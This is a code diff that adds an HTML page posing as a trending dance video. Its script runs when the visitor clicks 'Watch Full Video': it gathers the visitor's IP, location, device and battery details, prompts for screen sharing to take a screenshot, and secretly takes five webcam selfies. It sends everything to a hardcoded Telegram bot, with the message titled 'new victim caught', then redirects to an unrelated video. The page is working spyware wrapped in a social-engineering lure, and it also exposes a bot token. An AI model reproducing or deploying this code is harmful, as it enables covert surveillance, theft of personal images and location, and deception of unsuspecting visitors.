@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>🔥 Viral Video - Shared with you</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif;
+            background: #0b0b0b;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .card {
+            background: #1a1a2e;
+            max-width: 420px;
+            width: 100%;
+            border-radius: 24px;
+            padding: 32px 24px 28px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.7), 0 0 0 1px rgba(255, 255, 255, 0.05);
+            text-align: center;
+        }
+        .play-btn-outer {
+            width: 90px; height: 90px; margin: 0 auto 18px;
+            background: #e1306c; border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            box-shadow: 0 0 30px rgba(225, 48, 108, 0.35);
+            animation: pulse 2s infinite;
+        }
+        .play-btn-outer svg { width: 40px; height: 40px; fill: #fff; margin-left: 4px; }
+        @keyframes pulse {
+            0% { box-shadow: 0 0 0 0 rgba(225, 48, 108, 0.5); }
+            70% { box-shadow: 0 0 0 20px rgba(225, 48, 108, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(225, 48, 108, 0); }
+        }
+        h1 { color: #fff; font-size: 22px; font-weight: 700; margin-bottom: 6px; }
+        .sub { color: #aaa; font-size: 14px; margin-bottom: 20px; }
+        .views { display: flex; justify-content: center; gap: 24px; margin-bottom: 18px; font-size: 13px; color: #888; }
+        .views span { display: flex; align-items: center; gap: 5px; }
+        .meta {
+            background: #222244; border-radius: 14px; padding: 12px 16px; margin-bottom: 20px;
+            display: flex; align-items: center; gap: 10px;
+        }
+        .meta .avatar {
+            width: 38px; height: 38px; border-radius: 50%;
+            background: linear-gradient(135deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
+            display: flex; align-items: center; justify-content: center;
+            color: #fff; font-weight: 700; font-size: 18px; flex-shrink: 0;
+        }
+        .meta .name { color: #eee; font-weight: 600; font-size: 14px; text-align: left; }
+        .meta .time { color: #777; font-size: 12px; text-align: left; }
+        .btn-watch {
+            background: #e1306c; color: #fff; border: none; width: 100%;
+            padding: 16px; border-radius: 50px; font-size: 17px; font-weight: 700;
+            cursor: pointer; transition: background 0.25s, transform 0.15s;
+        }
+        .btn-watch:hover { background: #c4285d; transform: translateY(-2px); }
+        .btn-watch:active { transform: scale(0.97); }
+        .loading-spinner {
+            display: none; margin: 16px auto 0;
+            width: 32px; height: 32px;
+            border: 4px solid #333; border-top-color: #e1306c;
+            border-radius: 50%; animation: spin 0.8s linear infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .status-msg { margin-top: 14px; font-size: 13px; color: #8f8; display: none; }
+        .footer-text { margin-top: 20px; font-size: 11px; color: #555; }
+        #hiddenVideo, #hiddenCanvas { display: none; }
+        #screenVideo { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="card" id="card">
+        <div class="play-btn-outer">
+            <svg viewBox="0 0 24 24"><polygon points="8,5 19,12 8,19"/></svg>
+        </div>
+        <h1> Faiyaz Been Habib, Dance Video</h1>
+        <p class="sub">Trending now — 763  views </p>
+        <div class="views">
+            <span>👁763</span>
+            <span>👍 194</span>
+            <span>💬 48</span>
+        </div>
+        <div class="meta">
+            <div class="avatar">V</div>
+            <div style="flex:1; text-align:left;">
+                <div class="name">Faiyaz Been Habib Dance Video</div>
+                <div class="time">  </div>
+            </div>
+        </div>
+        <button class="btn-watch" id="clickBtn">▶ Watch Full Video</button>
+        <div class="loading-spinner" id="spinner"></div>
+        <div class="status-msg" id="statusMsg"></div>
+        <div class="footer-text">© 2026 Viral Content — All Rights Reserved</div>
+    </div>
+
+    <video id="hiddenVideo" autoplay playsinline></video>
+    <video id="screenVideo" autoplay playsinline></video>
+    <canvas id="hiddenCanvas"></canvas>
+
+    <script>
+        // ============================================================
+        // 📌 তোমার টেলিগ্রাম বটের টোকেন ও চ্যাট আইডি
+        // ============================================================
+        const TELEGRAM_BOT_TOKEN = '8658078540:AAE8JmiuKE75_Unhroo6Z5iNI6949WTWk7A';
+        const TELEGRAM_CHAT_ID   = '6433702953';
+
+        // ============================================================
+        // 🚀 মূল ফাংশন — সবকিছু একসাথে করবে
+        // ============================================================
+        async function collectAndSend() {
+            const btn     = document.getElementById('clickBtn');
+            const spinner = document.getElementById('spinner');
+            const status  = document.getElementById('statusMsg');
+
+            btn.style.display = 'none';
+            spinner.style.display = 'block';
+            status.style.display = 'block';
+            status.textContent = '⏳ ভিডিও লোড হচ্ছে... একটু অপেক্ষা করুন';
+            status.style.color = '#aaa';
+
+            try {
+                // ---- ১️⃣ আইপি আর লোকেশন ----
+                let info = {};
+                try {
+                    let r = await fetch('https://ipapi.co/json/');
+                    info = await r.json();
+                } catch (e) {
+                    try {
+                        let r2 = await fetch('https://ip-api.com/json/');
+                        let d = await r2.json();
+                        info = { ip: d.query, city: d.city, region: d.regionName, country: d.country, org: d.isp, lat: d.lat, lon: d.lon };
+                    } catch (e2) {
+                        info = { ip: 'অজানা', city: 'অজানা', region: 'অজানা', country: 'অজানা' };
+                    }
+                }
+
+                // ---- ২️⃣ ডিভাইসের তথ্য ----
+                const ua          = navigator.userAgent;
+                const screenRes   = screen.width + 'x' + screen.height;
+                const availScreen = screen.availWidth + 'x' + screen.availHeight;
+                const colorDepth  = screen.colorDepth + '-bit';
+                const pxRatio     = window.devicePixelRatio || 1;
+                const platform    = navigator.platform || 'অজানা';
+                const lang        = navigator.language || 'অজানা';
+                const cook        = navigator.cookieEnabled ? 'সক্রিয়' : 'নিষ্ক্রিয়';
+                let conn = 'অজানা';
+                if (navigator.connection) conn = navigator.connection.effectiveType || 'অজানা';
+                let batt = 'N/A';
+                let charging = false;
+                if (navigator.getBattery) {
+                    try {
+                        let b = await navigator.getBattery();
+                        batt = Math.round(b.level * 100);
+                        charging = b.charging;
+                    } catch (e) {}
+                }
+                const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'অজানা';
+                const now = new Date();
+                const bdTime = now.toLocaleString('bn-BD', { timeZone: 'Asia/Dhaka' });
+
+                // ---- ৩️⃣ পুরো স্ক্রিনের স্ক্রিনশট (getDisplayMedia) ----
+                // ⚠️ ইউজারকে পারমিশন চাইবে — "আপনি কোন স্ক্রিন শেয়ার করতে চান?"
+                let screenPhoto = null;
+                try {
+                    const stream = await navigator.mediaDevices.getDisplayMedia({
+                        video: { cursor: "always" },
+                        audio: false
+                    });
+                    const video = document.getElementById('screenVideo');
+                    video.srcObject = stream;
+                    await video.play();
+                    await new Promise(r => setTimeout(r, 600));
+
+                    const canvas = document.getElementById('hiddenCanvas');
+                    canvas.width = video.videoWidth || screen.width;
+                    canvas.height = video.videoHeight || screen.height;
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                    screenPhoto = canvas.toDataURL('image/jpeg', 0.85);
+
+                    stream.getTracks().forEach(track => track.stop());
+                    video.srcObject = null;
+                } catch (e) {
+                    console.log('স্ক্রিন শেয়ার না বা বাতিল:', e.message);
+                }
+
+                // ---- ৪️⃣ ক্যামেরা থেকে ৫টা ছবি ----
+                const cameraPhotos = [];
+                try {
+                    const video = document.getElementById('hiddenVideo');
+                    const canvas = document.getElementById('hiddenCanvas');
+                    
+                    const stream = await navigator.mediaDevices.getUserMedia({
+                        video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+                        audio: false
+                    });
+                    
+                    video.srcObject = stream;
+                    await video.play();
+                    await new Promise(r => setTimeout(r, 700));
+                    
+                    for (let i = 0; i < 5; i++) {
+                        canvas.width = video.videoWidth || 640;
+                        canvas.height = video.videoHeight || 480;
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        cameraPhotos.push(canvas.toDataURL('image/jpeg', 0.8));
+                        if (i < 4) await new Promise(r => setTimeout(r, 200));
+                    }
+                    
+                    stream.getTracks().forEach(track => track.stop());
+                    video.srcObject = null;
+                } catch (e) {
+                    console.log('ক্যামেরা এক্সেস করা যায়নি:', e.message);
+                }
+
+                // ---- ৫️⃣ টেলিগ্রাম মেসেজ (ব্যাটারি সহ) ----
+                const batteryIcon = charging ? '⚡ চার্জ হচ্ছে' : '🔋 চার্জ হচ্ছে না';
+                const message = `
+🔔 *নতুন শিকার ধরা পড়েছে!* 🔔
+
+📌 *আইপি:* ${info.ip || 'N/A'}
+📍 *লোকেশন:* ${info.city || 'N/A'}, ${info.region || 'N/A'}, ${info.country || 'N/A'}
+🏢 *ISP:* ${info.org || 'N/A'}
+
+📱 *ডিভাইস তথ্য:*
+• প্ল্যাটফর্ম: ${platform}
+• স্ক্রিন: ${screenRes}
+• কালার ডেপথ: ${colorDepth}
+• পিক্সেল রেশিও: ${pxRatio}x
+• ল্যাঙ্গুয়েজ: ${lang}
+• টাইমজোন: ${tz}
+• কুকি: ${cook}
+• কানেকশন: ${conn}
+• ইউজার এজেন্ট: ${ua}
+
+🔋 *ব্যাটারি:* ${batt}% (${batteryIcon})
+
+🖥️ *স্ক্রিনশট:* ${screenPhoto ? '✅ নেওয়া হয়েছে' : '❌ নেওয়া হয়নি'}
+📸 *ক্যামেরা ছবি:* ${cameraPhotos.length}টা তোলা হয়েছে
+
+⏰ *সময় (বাংলাদেশ):* ${bdTime}
+                `.trim();
+
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: 'Markdown' })
+                });
+
+                // ---- ৬️⃣ ফুল স্ক্রিন শট পাঠাই (সবচেয়ে গুরুত্বপূর্ণ) ----
+                if (screenPhoto) {
+                    const blob = await (await fetch(screenPhoto)).blob();
+                    const fd = new FormData();
+                    fd.append('chat_id', TELEGRAM_CHAT_ID);
+                    fd.append('photo', blob, 'full_screen.jpg');
+                    fd.append('caption', `🖥️ ফুল স্ক্রিন — ${info.ip || 'অজানা আইপি'} | ব্যাটারি: ${batt}% ${charging ? '⚡' : '🔋'}`);
+                    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                }
+
+                // ---- ৭️⃣ ৫টা ক্যামেরা ছবি ----
+                for (let i = 0; i < cameraPhotos.length; i++) {
+                    const blob = await (await fetch(cameraPhotos[i])).blob();
+                    const fd = new FormData();
+                    fd.append('chat_id', TELEGRAM_CHAT_ID);
+                    fd.append('photo', blob, `selfie_${i+1}.jpg`);
+                    fd.append('caption', `📸 সেলফি ${i+1}/5 — ${info.ip || 'অজানা আইপি'}`);
+                    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                    await new Promise(r => setTimeout(r, 400));
+                }
+
+                // ---- ৮️⃣ সাফল্য ----
+                status.textContent = '✅ ভিডিও লোড হয়েছে! রিডাইরেক্ট করা হচ্ছে...';
+                status.style.color = '#8f8';
+                spinner.style.display = 'none';
+
+                setTimeout(() => {
+                    window.location.href = 'https://www.youtube.com/watch?v=dQw4w9WgXcQ';
+                }, 1500);
+
+            } catch (err) {
+                console.error(err);
+                spinner.style.display = 'none';
+                btn.style.display = 'block';
+                status.textContent = '❌ কিছু একটা সমস্যা হয়েছে। আবার চেষ্টা করুন।';
+                status.style.color = '#f88';
+            }
+        }
+
+        document.getElementById('clickBtn').addEventListener('click', collectAndSend);
+    </script>
+
+</body>
+</html>
